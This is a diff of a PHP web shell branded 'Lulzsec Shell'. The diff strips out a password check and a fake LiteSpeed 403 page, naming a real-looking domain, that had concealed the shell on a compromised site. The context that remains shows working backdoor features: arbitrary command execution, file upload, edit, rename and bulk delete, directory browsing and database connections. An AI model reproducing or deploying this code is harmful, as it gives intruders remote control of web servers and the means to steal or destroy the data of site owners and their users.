@@ -1,29 +1,5 @@
 <?php
 session_start();
-$h=md5('rehan1337');
-if($_SERVER['REQUEST_METHOD']==='POST'&&isset($_POST['auth_pass'])){if(md5($_POST['auth_pass'])===$h){$_SESSION['a']=1;}else{header("HTTP/1.1 404 Not Found");die('<html><body><h1>404 Not Found</h1></body></html>');}}
-if(isset($_GET['logout'])){session_destroy();header("Location: ?");exit;}
-if(!isset($_SESSION['a'])){
-header("HTTP/1.1 403 Forbidden");
-echo '<!DOCTYPE html><html><head><title>403 Forbidden</title><style>
-body{background:#fff;color:#333;font-family:Arial,sans-serif;text-align:center;padding:50px;margin:0}
-h1{font-size:50px;margin-bottom:10px}
-p{font-size:18px;color:#666}
-hr{border:0;border-top:1px solid #ccc;margin:20px auto;max-width:600px}
-#l{position:absolute;top:10px;left:10px;opacity:.05;transition:opacity .3s;display:flex;align-items:center;gap:5px;font-family:monospace;font-size:14px;color:#333;cursor:pointer}
-#l:hover{opacity:1}
-#l input[type=password]{border:1px solid #ccc;padding:2px;font-size:12px;width:100px;background:#fff;color:#000;outline:none;display:none}
-#l:hover input[type=password]{display:block}
-</style></head><body>
-<form id="l" method="POST" autocomplete="off"><span>[login]</span><input type="password" name="auth_pass" placeholder="pass..."></form>
-<h1>Forbidden</h1>
-<p>You don\'t have permission to access this resource.</p>
-<hr>
-<p>Additionally, a 403 Forbidden error was encountered while trying to use an ErrorDocument to handle the request.</p>
-<hr>
-<p style="font-size:14px;color:#999">LiteSpeed (Linux) Server at goldenswan.ca Port 443</p>
-</body></html>';
-exit;}
 
 $d=isset($_GET['dir'])?realpath($_GET['dir']):getcwd();
 if(!$d||!is_dir($d))$d=getcwd();
@@ -90,7 +66,6 @@ if(isset($_POST['new_folder'])&&!empty($_POST['new_folder'])){$t=$d.DIRECTORY_SE
 if(isset($_POST['rename_from'],$_POST['rename_to'])){$f=$d.DIRECTORY_SEPARATOR.basename($_POST['rename_from']);$t=$d.DIRECTORY_SEPARATOR.basename($_POST['rename_to']);if(file_exists($f)&&rename($f,$t))$m='Renamed.';else$m='Rename failed.';}
 if(isset($_POST['save_file'],$_POST['content'])){$t=$d.DIRECTORY_SEPARATOR.basename($_POST['save_file']);if(file_put_contents($t,$_POST['content'])!==false)$m='File saved.';else$m='Save failed.';}
 
-// --- BULK DELETE CHECKBOX ---
 if(isset($_POST['delete_selected'],$_POST['items'])&&is_array($_POST['items'])){
 $cnt=0;
 foreach($_POST['items'] as $item){
@@ -163,7 +138,7 @@ th{font-weight:400;color:var(--a);text-transform:uppercase;font-size:12px}td a{f
 .db-list a:hover{background:#111;color:#fff}
 input[type=checkbox]{cursor:pointer;transform:scale(1.2)}
 </style></head><body><div class="c">
-<div class="h"><img src="https://new.avestahost.com/lul.jpg" onerror="this.style.display='none'"><div><h1>Lulzsec Shell</h1><p>Rehan1337 x INDONESIA DARKNET</p></div><a href="?logout=1" class="lo">[ LOGOUT ]</a></div>
+<div class="h"><img src="https://new.avestahost.com/lul.jpg" onerror="this.style.display='none'"><div><h1>Lulzsec Shell</h1><p>Rehan1337 x INDONESIA DARKNET</p></div></div>
 <div class="n"><span>NAVIGATION:</span> <?=$br?></div>
 <div class="s"><span>SERVER INFO:</span>
 <?=h($si)?>
@@ -171,7 +146,6 @@ input[type=checkbox]{cursor:pointer;transform:scale(1.2)}
 <?php if($m):?><div class="m">> <?=$m?></div><?php endif;?>
 
 <div class="t">
-<!-- BARIS 1: FILE OPS -->
 <form method="POST" enctype="multipart/form-data"><input type="file" name="file" required><input type="submit" value="[ UPLOAD ]" class="btn"></form>
 <button class="btn" onclick="var n=prompt('File name:');if(n){document.getElementById('nf').value=n;document.getElementById('cf').submit()}">+ FILE</button>
 <button class="btn" onclick="var n=prompt('Folder name:');if(n){document.getElementById('nd').value=n;document.getElementById('cd').submit()}">+ FOLDER</button>
@@ -179,11 +153,9 @@ input[type=checkbox]{cursor:pointer;transform:scale(1.2)}
 <button class="btn bd" onclick="document.getElementById('dbModal').style.display='block'">[ DB CONNECT ]</button>
 <form method="POST"><?php if($lk):?><button type="submit" name="unlock_shell" class="btn bu" onclick="return confirm('Unlock shell?')">[ UNLOCK ]</button><?php else:?><button type="submit" name="lock_shell" class="btn bl" onclick="return confirm('LOCK SHELL?')">[ LOCK ]</button><?php endif;?></form>
 
-<!-- BARIS 2: COMMAND EXEC -->
 <div class="cw"><form method="POST" style="width:100%;display:flex;gap:5px"><span style="color:var(--a);align-self:center">$</span><input type="text" name="cmd" placeholder="command..." autofocus><input type="submit" value="[ EXECUTE ]" class="btn"></form></div>
 </div>
 
-<!-- DB MODAL POPUP -->
 <div id="dbModal" class="modal">
 <div class="modal-content">
 <div class="modal-header"><h2>Database Connection</h2><span class="close" onclick="document.getElementById('dbModal').style.display='none'">&times;</span></div>
@@ -212,7 +184,6 @@ input[type=checkbox]{cursor:pointer;transform:scale(1.2)}
 </div>
 <?php endif;?>
 
-<!-- BULK DELETE FORM -->
 <form method="POST" id="bulkForm">
 <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:5px">
 <div style="font-size:12px;color:#888">*centang file/folder lalu klik delete selected</div>
